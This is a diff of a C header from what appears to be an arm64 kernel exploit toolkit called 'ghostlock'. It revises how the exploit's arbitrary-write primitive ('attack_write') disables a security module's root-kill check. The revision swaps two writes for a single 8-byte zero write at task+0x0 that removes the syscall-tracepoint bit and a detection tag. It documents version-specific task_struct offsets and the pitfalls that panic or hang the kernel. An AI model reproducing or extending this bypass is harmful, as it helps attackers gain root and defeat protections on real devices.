@@ -6,25 +6,34 @@
  * A is already 0, so an already-tagged task keeps both tags, and its next
  * syscall return with euid or fsuid 0 is killed by the sys_exit rule. Only
  * the exploit's own write can clear the tags; the policy and the target
- * addresses live here once, and each caller supplies its own 8-byte
- * zero-write vehicle (the route's attack_write, or the timer's plant).
+ * address live here once, and each caller supplies its own 8-byte zero-write
+ * vehicle (the route's attack_write, or the timer's plant).
  *
- * Layout (PD2507 6.6.127, from BTF; the 6.1 tree the backend was ported from
- * keeps the same bytes):
- *   task+0x00  thread_info.flags   tag A at +0x6, and the 0x400 syscall
- *                                  tracepoint bit in the same word
- *   task+0x28  thread_info.cpu     the 8-byte window that carries tag B
- *                                  starts here; cpu is repaired by the wake
- *   task+0x2c  tag B (padding)     never write at +0x2c itself: that window
- *                                  would reach __state at +0x30
+ * The clear is ONE 8-byte zero write at task+0x0 (thread_info.flags):
+ *   task+0x00  thread_info.flags   tag A at +0x4 (6.1) or +0x6 (6.6/6.12)
+ *                                  and the TIF_SYSCALL_TRACEPOINT bit
+ *   task+0x2c  tag B (padding)     deliberately left as 1; never write it or
+ *                                  its aligned +0x28 window (see below)
  *
- * No 5.x direction: on 5.10, +0x28 is thread_info.scs_sp, and zeroing it
- * panics a CONFIG_SHADOW_CALL_STACK kernel. Auto clears only when a vr
- * module is loaded AND the profile's kernel major is >= 6.
+ * The flags word disables the module's only kill gate: vr.ko registers its
+ * kill handler on the sys_exit tracepoint, which arm64 syscall_trace_exit()
+ * calls only while TIF_SYSCALL_TRACEPOINT is set. Clearing the whole word
+ * removes that bit (and tag A), so the surviving tag B = 1 is never
+ * evaluated. The module's cred hook keys on tag A and clears both tags on
+ * the untagged system/root path.
  *
- * There is no read-back: neither write vehicle can verify a zero landed. A
- * partial result is the fatal (0,1) state, so a caller that sees any failure
- * must not release the task into a syscall return. */
+ * The old second write at (task+0x2c)&~7 = task+0x28 was removed: that word
+ * is thread_info.cpu on 6.x and thread_info.scs_sp on 5.10
+ * (CONFIG_SHADOW_CALL_STACK=y), so zeroing it clobbers a live field (6.12
+ * cpu hangs, 5.10 scs_sp panics). Writing at +0x2c itself would reach
+ * __state at +0x30 — never do that either.
+ *
+ * No 5.x direction: auto clears only when a vr module is loaded AND the
+ * profile's kernel major is >= 6 (the 5.10 modules have no tag core).
+ *
+ * There is no read-back: the write vehicle cannot verify a zero landed. A
+ * caller that sees a failure must not release the task into a syscall
+ * return (the task would still be tagged). */
 
 #ifndef GHOSTLOCK_VRKO_TAG_H
 #define GHOSTLOCK_VRKO_TAG_H
@@ -57,14 +66,12 @@ struct vrko_decision {
 };
 
 struct vrko_targets {
-    unsigned long long flags_word; /* task + 0x0   */
-    unsigned long long tag_b_word; /* (task + 0x2c) & ~7 */
+    unsigned long long flags_word; /* task + 0x0 */
 };
 
 enum {
     VRKO_CLEAR_OK = 0,
-    VRKO_CLEAR_FLAGS_FAILED = 1,
-    VRKO_CLEAR_TAGB_FAILED = 2
+    VRKO_CLEAR_FLAGS_FAILED = 1
 };
 
 /* Lenient tri-state: on/1/true and off/0/false are explicit; anything else
@@ -85,12 +92,12 @@ void vrko_probe_modules(struct vrko_probe *p);
 /* User choice against the recommendation. On/Off are final. */
 struct vrko_decision vrko_decide(int mode, int major, const struct vrko_probe *p);
 
-/* The two 8-byte zero-write targets for a task. */
+/* The single 8-byte zero-write target for a task. */
 void vrko_plan(unsigned long long task, struct vrko_targets *t);
 
-/* Write flags_word first, then tag_b_word; stop at the first failure.
- * write_zero returns 0 on success, non-zero on failure. `what` is a
- * caller-facing label ("VR: flags+tagA" / "VR: tagB"). */
+/* Write flags_word (tag A + the syscall-tracepoint bit); tag B is deliberately
+ * left untouched. write_zero returns 0 on success, non-zero on failure. `what`
+ * is a caller-facing label ("VR: flags+tagA"). */
 int vrko_clear(const struct vrko_targets *t,
                int (*write_zero)(void *ctx, unsigned long long addr, const char *what),
                void *ctx);
